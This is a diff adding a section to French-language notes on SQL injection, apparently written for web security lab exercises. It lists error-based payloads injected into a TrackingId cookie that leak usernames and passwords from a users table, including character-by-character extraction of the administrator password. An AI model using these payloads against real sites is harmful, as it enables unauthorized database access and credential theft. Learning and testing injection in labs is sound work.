@@ -197,3 +197,33 @@ TrackingId=xyz'||(SELECT CASE WHEN SUBSTR(password,2,1)='§a§' THEN TO_CHAR(1/0
 TrackingId=xyz'||(SELECT CASE WHEN SUBSTR(password,3,1)='§a§' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
 ```
 Vérifiez les erreurs retournées pour obtenir le mot de passe complet.
+
+## SQL Injection basée sur des erreurs visibles
+
+
+### Vérifier le comportement des erreurs
+
+```
+TrackingId=ogAZZfxtOKUELbuJ'
+TrackingId=ogAZZfxtOKUELbuJ'--
+```
+
+### Convertir les types de données en un format incompatible ( comme char vers int) pour provoquer des erreurs
+
+```
+TrackingId=ogAZZfxtOKUELbuJ' AND CAST((SELECT 1) AS int)--
+TrackingId=ogAZZfxtOKUELbuJ' AND 1=CAST((SELECT 1) AS int)--
+```
+
+### Récupérer les noms d'utilisateurs de la bdd
+
+```
+TrackingId=ogAZZfxtOKUELbuJ' AND 1=CAST((SELECT username FROM users) AS int)--
+TrackingId=' AND 1=CAST((SELECT username FROM users) AS int)--
+TrackingId=' AND 1=CAST((SELECT username FROM users LIMIT 1) AS int)--
+TrackingId=' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--
+```
+
+
+
+
